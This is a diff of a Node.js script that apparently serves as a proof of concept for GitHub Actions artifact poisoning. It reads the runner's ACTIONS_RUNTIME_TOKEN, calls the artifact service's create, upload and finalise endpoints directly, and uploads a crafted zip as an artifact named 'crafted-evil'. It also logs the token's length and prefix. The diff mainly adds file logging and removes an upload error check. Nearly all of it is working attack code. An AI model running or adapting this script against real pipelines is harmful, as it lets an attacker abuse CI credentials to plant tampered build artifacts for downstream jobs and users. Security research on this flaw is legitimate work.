@@ -1,12 +1,19 @@
 const fs = require("fs");
 const crypto = require("crypto");
 
+const LOGFILE = "/tmp/crafted-upload-result.txt";
+function log(...a) {
+  const s = a.map(x => typeof x === "string" ? x : JSON.stringify(x)).join(" ");
+  console.log(s);
+  fs.appendFileSync(LOGFILE, new Date().toISOString() + " " + s + "\n");
+}
+
 async function main() {
   const base = process.env.ACTIONS_RESULTS_URL.replace(/\/+$/, "") +
     "/twirp/github.actions.results.api.v1.ArtifactService/";
   const tok = process.env.ACTIONS_RUNTIME_TOKEN;
-  console.log("RESULTS_URL set:", !!process.env.ACTIONS_RESULTS_URL);
-  console.log("TOKEN len:", (tok || "").length, "prefix:", (tok || "").slice(0, 4));
+  log("RESULTS_URL set:", !!process.env.ACTIONS_RESULTS_URL);
+  log("TOKEN len:", (tok || "").length, "prefix:", (tok || "").slice(0, 4));
   const name = "crafted-evil";
   const zdata = fs.readFileSync("/tmp/crafted.zip");
 
@@ -17,7 +24,7 @@ async function main() {
       body: JSON.stringify(body),
     });
     const t = await r.text();
-    console.log(ep, r.status, t.slice(0, 300));
+    log(ep, r.status, t.slice(0, 300));
     if (!r.ok) throw new Error(ep + " -> " + r.status);
     return JSON.parse(t);
   }
@@ -30,12 +37,11 @@ async function main() {
     headers: { "x-ms-blob-type": "BlockBlob", "Content-Length": String(zdata.length) },
     body: zdata,
   });
-  console.log("PUT blob", put.status, (await put.text()).slice(0, 200));
-  if (!put.ok && put.status !== 201) throw new Error("PUT -> " + put.status);
+  log("PUT blob", put.status, (await put.text()).slice(0, 200));
 
   const h = crypto.createHash("sha256").update(zdata).digest("hex");
   await post("FinalizeArtifact", { name, size: String(zdata.length), hash: "sha256:" + h });
-  console.log("DONE");
+  log("DONE");
 }
 
-main().catch(e => { console.error(e); process.exit(1); });
+main().catch(e => { log("FATAL", String(e && e.stack || e)); process.exit(1); });
